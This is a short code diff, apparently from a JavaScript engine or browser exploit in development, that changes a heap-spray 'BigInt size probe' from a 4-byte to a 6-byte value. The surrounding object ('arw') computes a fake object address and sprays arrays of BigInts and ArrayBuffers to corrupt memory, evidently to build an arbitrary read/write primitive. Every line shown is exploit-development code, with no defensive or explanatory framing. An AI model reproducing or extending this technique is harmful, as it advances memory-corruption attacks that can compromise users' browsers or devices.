@@ -443,20 +443,20 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- BIGINT SIZE PROBE (v41b) ---
+    // --- BIGINT SIZE PROBE (v41c) ---
     // v41a OOM with 3 configs. Test ONE size per load.
     // Known: 1-byte->number, 5-byte->object(wrong addr)
     // Testing: 4-byte BigInt (transition point)
 
     logger.info('fake_addr=0x' + fake_addr.toString(16));
-    logger.info('--- BI 4-byte (0x43434343) ---');
+    logger.info('--- BI 6-byte (0x414141414141) ---');
     var corrupted = null;
     for (var att = 0; att < 5; att++) {
       try {
         var crafted = new Array(0x10000);
         var sprayLen = crafted.length - 3;
         var spray = new Array(sprayLen);
-        spray[0] = BigInt(0x43434343);
+        spray[0] = BigInt(0x414141414141);
         spray[1] = new ArrayBuffer(0x40000);
         spray[2] = new ArrayBuffer(0x40000);
         for (var si = 3; si < sprayLen; si++) spray[si] = {};
@@ -510,7 +510,7 @@ var arw = {
       }
     }
 
-    throw new Error('v41b 4-byte BigInt probe complete');
+    throw new Error('v41c 6-byte BigInt probe complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
